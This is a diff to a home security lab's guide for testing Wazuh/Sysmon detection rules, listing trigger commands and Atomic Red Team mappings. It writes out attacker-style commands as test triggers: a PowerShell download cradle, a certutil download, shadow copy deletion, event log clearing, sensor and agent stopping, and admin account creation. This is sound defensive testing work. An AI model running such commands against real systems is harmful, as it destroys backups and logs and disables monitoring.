@@ -37,7 +37,32 @@ Run these from **cmd.exe** (or Win+R) unless it says otherwise, so each test sta
 | 100511 | `powershell -c "IEX ((New-Object Net.WebClient).DownloadString('https://example.com'))"` (fails harmlessly, the page is not PowerShell) | Email: download cradle, from event 4104. |
 | 100542/100543 | `schtasks /create /tn HomeSocTest /tr "powershell -c Get-Date" /sc once /st 23:59` then `schtasks /delete /tn HomeSocTest /f` | Email: suspicious scheduled task. |
 | 100540 | In cmd.exe: `reg add HKCU\Software\Microsoft\Windows\CurrentVersion\Run /v HomeSocTest /d "%TEMP%\x.exe" /f` then `reg delete HKCU\Software\Microsoft\Windows\CurrentVersion\Run /v HomeSocTest /f` (cmd expands `%TEMP%`; PowerShell does not) | Email: autorun to a suspicious location (via built-in 92302, reg.exe). |
-| 100532 | Elevated cmd.exe: `powershell -c "Add-MpPreference -ExclusionPath C:\HomeSocTest"` then `powershell -c "Remove-MpPreference -ExclusionPath C:\HomeSocTest"` | Email from Sysmon (100532) and from Defender event 5007 (100531). Typed straight into an open PowerShell window it starts no new process, so only 100531 fires. |
+| 100532 | Elevated cmd.exe: `powershell -c "Add-MpPreference -ExclusionPath C:\HomeSocTest"` then `powershell -c "Remove-MpPreference -ExclusionPath C:\HomeSocTest"` | Adding: email from Sysmon (100532) and from Defender event 5007 (100531). Removing: 100532 does not match `Remove-`, and 100531 stays quiet because the path is only in the *old* value. Typed straight into an open PowerShell window it starts no new process, so only 100531 fires. |
+
+### New detections (100570-100581)
+
+Most command-line rules can be tested with the **`echo` trick**: run from Win+R,
+`cmd /c echo <command>` starts a `cmd.exe` whose command line contains the text,
+but `echo` only prints it, so nothing runs. Each of these emails at once.
+
+| Rule | What to run | Undo | Expected |
+|---|---|---|---|
+| 100570 | Win+R: `cmd /c echo sc stop Sysmon64 & pause` | none (nothing ran) | Email: stop or remove a security sensor (level 13). |
+| 100575 | Win+R: `cmd /c echo vssadmin delete shadows /all /quiet & pause` | none | Email: backups or shadow copies being deleted (level 14). |
+| 100576 | Win+R: `cmd /c echo wevtutil cl Security & pause` | none | Email: command to clear event logs. |
+| 100580 | Win+R: `cmd /c echo certutil -urlcache -split -f http://example.com/x.txt x.txt & pause` | none | Email: Windows binary used to download. |
+| 100577, 100579, 100576 | Elevated PowerShell: `New-EventLog -LogName HomeSocTest -Source HomeSocTest; Clear-EventLog -LogName HomeSocTest` | `Remove-EventLog -LogName HomeSocTest` (also alerts: 100576/100577) | Emails: script clears logs (100577) and System event 104 (100579). This clears only the test log you just made. |
+| 100572 | Elevated: `sysmon64 -c C:\Projects\Home_SOC_Lab\endpoint\sysmon\sysmonconfig.xml` (re-applies the same config) | none | Email: Sysmon configuration changed. |
+| 100571 | Elevated cmd: `sc stop Sysmon64` and then right away `sc start Sysmon64` | the `sc start` | Emails: 100570 (command) and 100571 (Sysmon event 4). Sysmon is off for a few seconds. |
+| 100574, 100573 | Elevated cmd: `net stop WazuhSvc`, wait 1 minute, `net start WazuhSvc` | the `net start` | Email: agent stopped (100574), and 100570 for the command. 100573 only fires if the agent stays silent past the manager's disconnect timeout (about 10 minutes). |
+| 100581 | Elevated cmd: `net user homesoctest Test-Only-1234! /add` | `net user homesoctest /delete` | Email: new user account created. |
+| 60154 (built-in) | After the line above: `net localgroup Administrators homesoctest /add` | `net localgroup Administrators homesoctest /delete`, then delete the user | Email from the built-in rule 60154 (level 12). |
+| 100578 | **Only in a VM.** `wevtutil cl Security` clears the real Security log. | cannot be undone | Email: Security log cleared. On the PC, rely on the engine test sample instead. |
+
+The Security channel query in `endpoint/wazuh-agent/ossec.conf` drops only noisy
+object-access and filtering events (5145, 5156, 4656, 4663, ...). 4720, 4728,
+4732 and 1102 are all collected. Windows 11 audits user and group management by
+default. Check with `auditpol /get /category:"Account Management"` (elevated).
 
 ## Atomic Red Team
 
@@ -65,6 +90,11 @@ IEX (IWR 'https://raw.githubusercontent.com/redcanaryco/invoke-atomicredteam/mas
 | T1053.005 Scheduled task | "Scheduled Task Startup Script" / "Scheduled task Local" | 100542, 100543 |
 | T1543.003 Service | "Modify Fax service to run PowerShell" / "Service Installation CMD" | 100544 |
 | T1546.003 WMI | "Persistence via WMI Event Subscription - CommandLineEventConsumer" | 100545 |
+| T1490 Inhibit recovery | **VM only.** "Windows - Delete Volume Shadow Copies" / "Windows - Disable Windows Recovery Console Repair" | 100575 |
+| T1070.001 Clear logs | **VM only.** "Clear Logs" / "Delete System Logs Using Clear-EventLog" | 100576-100579 |
+| T1105 / T1218 | "certutil download (urlcache)" / "Mshta executes JavaScript Scheme" / "Regsvr32 remote COM scriptlet execution" / "Download with BITSAdmin" | 100580 |
+| T1136.001 Local account | "Create a new user in a command prompt" | 100581 |
+| T1562.001 Sensors | "Unload Sysmon Filter Driver" / "Uninstall Sysmon" | 100570, 100571 |
 
 Example run, showing details first and cleaning up after:
 
